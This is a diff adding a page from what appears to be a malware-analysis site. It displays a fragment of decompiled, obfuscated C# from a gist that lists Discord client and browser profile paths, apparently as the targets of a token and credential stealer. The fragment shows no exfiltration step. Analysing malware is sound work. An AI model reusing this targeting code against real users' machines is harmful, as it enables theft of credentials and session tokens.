@@ -1,0 +1,179 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Complete Gist Analysis</title>
+    <link rel="stylesheet" href="../style.css">
+    <link rel="stylesheet" href="../prism/prism.css">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700;900&family=Share+Tech+Mono&display=swap" rel="stylesheet">
+</head>
+<body>
+    <div class="scanlines"></div>
+    
+    <!-- Языковой переключатель -->
+    <div class="lang-switcher">
+        <button class="lang-btn active" data-lang="en">EN</button>
+        <button class="lang-btn" data-lang="ru">RU</button>
+    </div>
+    
+    <div class="container">
+        <header class="header">
+            <h1 class="title">
+                <i class="fab fa-github"></i>
+                <span data-i18n="full_gist_title">COMPLETE GIST ANALYSIS</span>
+            </h1>
+            <div class="terminal-prompt">
+                <span class="prompt">root@gist-analysis:~$</span>
+                <span class="command typing" data-i18n="gist_command">analyze --full --source=gist</span>
+            </div>
+        </header>
+
+        <main class="main-content">
+            <div class="code-navigation">
+                <a href="../index.html" class="nav-btn">
+                    <i class="fas fa-arrow-left"></i>
+                    <span data-i18n="back_to_analysis">BACK TO ANALYSIS</span>
+                </a>
+            </div>
+
+            <div class="gist-header">
+                <h2><i class="fas fa-external-link-alt"></i> https://gist.github.com/KayleMine/295a33ab6e457668d8590b9f1de675d4</h2>
+
+            </div>
+
+            <div class="code-container">
+                <div class="code-header">
+                </div>
+                
+                <pre class="line-numbers"><code class="language-csharp">
+	[StructLayout(LayoutKind.Auto)]
+	private struct Struct71 : IAsyncStateMachine
+	{
+		// Token: 0x0600072E RID: 1838 RVA: 0x00054A38 File Offset: 0x00052C38
+		void IAsyncStateMachine.MoveNext()
+		{
+			int num = this.int_0;
+			try
+			{
+				TaskAwaiter awaiter;
+				if (num != 0)
+				{
+					Class154.list_0.Clear();
+					List<Task> list = new List<Task>();
+					Dictionary<string, string>.Enumerator enumerator = new Dictionary<string, string>
+					{
+						{
+							"Discord",
+							Path.Combine(Class154.string_0, "discord")
+						},
+						{
+							"Discord Canary",
+							Path.Combine(Class154.string_0, "discordcanary")
+						},
+						{
+							"Lightcord",
+							Path.Combine(Class154.string_0, "Lightcord")
+						},
+						{
+							"Discord PTB",
+							Path.Combine(Class154.string_0, "discordptb")
+						},
+						{
+							"Opera",
+							Path.Combine(Class154.string_0, "Opera Software", "Opera Stable")
+						},
+						{
+							"Opera GX",
+							Path.Combine(Class154.string_0, "Opera Software", "Opera GX Stable")
+						},
+						{
+							"Amigo",
+							Path.Combine(Class154.string_1, "Amigo", "User Data")
+						},
+						{
+							"Torch",
+							Path.Combine(Class154.string_1, "Torch", "User Data")
+						},
+						{
+							"Kometa",
+							Path.Combine(Class154.string_1, "Kometa", "User Data")
+						},
+						{
+							"Orbitum",
+							Path.Combine(Class154.string_1, "Orbitum", "User Data")
+						},
+						{
+							"CentBrowse",
+							Path.Combine(Class154.string_1, "CentBrowser", "User Data")
+						},
+						{
+							"7Sta",
+							Path.Combine(Class154.string_1, "7Star", "7Star", "User Data")
+						},
+						{
+							"Sputnik",
+							Path.Combine(Class154.string_1, "Sputnik", "Sputnik", "User Data")
+						},
+						{
+							"Vivaldi",
+							Path.Combine(Class154.string_1, "Vivaldi", "User Data")
+						},
+						{
+							"Chrome SxS",
+							Path.Combine(Class154.string_1, "Google", "Chrome SxS", "User Data")
+						},
+						{
+							"Chrome",
+							Path.Combine(Class154.string_1, "Google", "Chrome", "User Data")
+						},
+						{
+							"FireFox",
+							Path.Combine(Class154.string_0, "Mozilla", "Firefox", "Profiles")
+						},
+						{
+							"Epic Privacy Browse",
+							Path.Combine(Class154.string_1, "Epic Privacy Browser", "User Data")
+						},
+						{
+							"Microsoft Edge",
+							Path.Combine(Class154.string_1, "Microsoft", "Edge", "User Data")
+						},
+						{
+							"Uran",
+							Path.Combine(Class154.string_1, "uCozMedia", "Uran", "User Data")
+						},
+						{
+							"Yandex",
+							Path.Combine(Class154.string_1, "Yandex", "YandexBrowser", "User Data")
+						},
+						{
+							"Brave",
+							Path.Combine(Class154.string_1, "BraveSoftware", "Brave-Browser", "User Data")
+						},
+						{
+							"Iridium",
+							Path.Combine(Class154.string_1, "Iridium", "User Data")
+						}
+					}.GetEnumerator();
+                </code></pre>
+            </div>
+        </main>
+        
+        <footer class="footer">
+            <div class="footer-content">
+                <a href="gh_references.html" class="next-btn">
+                    <i class="fab fa-github"></i>
+                    <span data-i18n="footer_btn">GITHUB REFERENCES</span>
+                    <i class="fas fa-arrow-right"></i>
+                </a>
+            </div>
+        </footer>
+    </div>
+    
+    <script src="../translations.js"></script>
+    <script src="../script.js"></script>
+    <script src="../prism/prism.js"></script>
+</body>
+</html>
